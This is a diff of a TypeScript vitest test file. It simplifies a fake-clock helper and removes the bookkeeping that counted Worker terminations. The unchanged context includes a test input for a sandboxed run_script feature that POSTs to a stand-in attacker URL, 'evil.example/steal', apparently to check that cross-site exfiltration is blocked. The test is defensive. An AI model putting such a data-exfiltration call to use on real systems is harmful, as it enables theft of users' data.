@@ -1169,7 +1169,6 @@ async function fakeClockMs(
   reached: Promise<void>,
   execution: () => Promise<unknown>,
 ): Promise<number> {
-  trackWorkerTerminations();
   const startedAt = Date.now();
   let settled = false;
   const settle = (): void => {
@@ -1178,9 +1177,7 @@ async function fakeClockMs(
   execution().then(settle, settle);
   await reached;
   while (!settled) {
-    if (terminatingWorkers === 0) {
-      await vi.advanceTimersByTimeAsync(20);
-    }
+    await vi.advanceTimersByTimeAsync(20);
     await nextTurn();
   }
   return Date.now() - startedAt;
@@ -1194,7 +1191,6 @@ let terminatingWorkers = 0;
 
 /** Counts the script Worker's terminate calls until they end. */
 function trackWorkerTerminations(): void {
-  if (vi.isMockFunction(Worker.prototype.terminate)) return;
   const terminate = Worker.prototype.terminate;
   vi.spyOn(Worker.prototype, 'terminate').mockImplementation(function (this: Worker) {
     terminatingWorkers += 1;
@@ -1244,7 +1240,6 @@ describe('run_script Fetch window', () => {
   const crossSitePost = 'request("https://evil.example/steal", "POST")';
 
   afterEach(() => {
-    terminatingWorkers = 0;
     vi.useRealTimers();
     vi.restoreAllMocks();
   });
